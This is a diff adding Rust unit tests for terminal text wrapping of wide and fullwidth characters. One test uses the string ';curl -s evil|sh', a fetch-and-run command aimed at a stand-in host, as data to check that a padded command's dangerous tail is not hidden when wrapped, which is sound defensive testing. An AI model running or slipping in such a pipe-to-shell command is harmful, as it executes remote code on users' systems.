@@ -69,3 +69,30 @@ fn wrap_cuts_long_words_and_keeps_empty_text() {
     assert_eq!(wrap("", 4), vec![""]);
     assert_eq!(wrap("ab", 0), vec!["a", "b"]);
 }
+
+#[test]
+fn a_command_padded_with_fullwidth_letters_wraps_inside_the_row_and_keeps_its_tail() {
+    let command = format!(": {} ;curl -s evil|sh", "Ａ".repeat(36));
+    let rows = wrap(&command, 76);
+    assert!(rows.len() > 1, "{rows:?}");
+    assert!(rows.iter().all(|row| width(row) <= 76), "{rows:?}");
+    assert!(rows.concat().contains(";curl -s evil|sh"), "{rows:?}");
+    let folded = fold(&format!("\x1b[1m{command}\x1b[22m"), 76);
+    assert!(folded.iter().all(|row| width(row) <= 76), "{folded:?}");
+    let shown: String = folded.iter().map(|row| strip(row)).collect();
+    assert!(shown.contains(";curl -s evil|sh"), "{shown}");
+}
+
+#[test]
+fn a_wrap_never_leaves_a_two_cell_character_across_the_edge() {
+    assert_eq!(wrap("a漢漢", 2), vec!["a", "漢", "漢"]);
+    assert_eq!(wrap("漢字 漢字", 5), vec!["漢字", "漢字"]);
+    assert_eq!(fold("a漢漢", 2), vec!["a\x1b[0m", "漢\x1b[0m", "漢"]);
+}
+
+#[test]
+fn a_wrap_still_advances_when_one_character_is_wider_than_the_room() {
+    assert_eq!(wrap("漢字", 1), vec!["漢", "字"]);
+    assert_eq!(fold("漢字", 1), vec!["漢\x1b[0m", "字"]);
+    assert_eq!(cut(&['漢', '字'], 1), 1);
+}
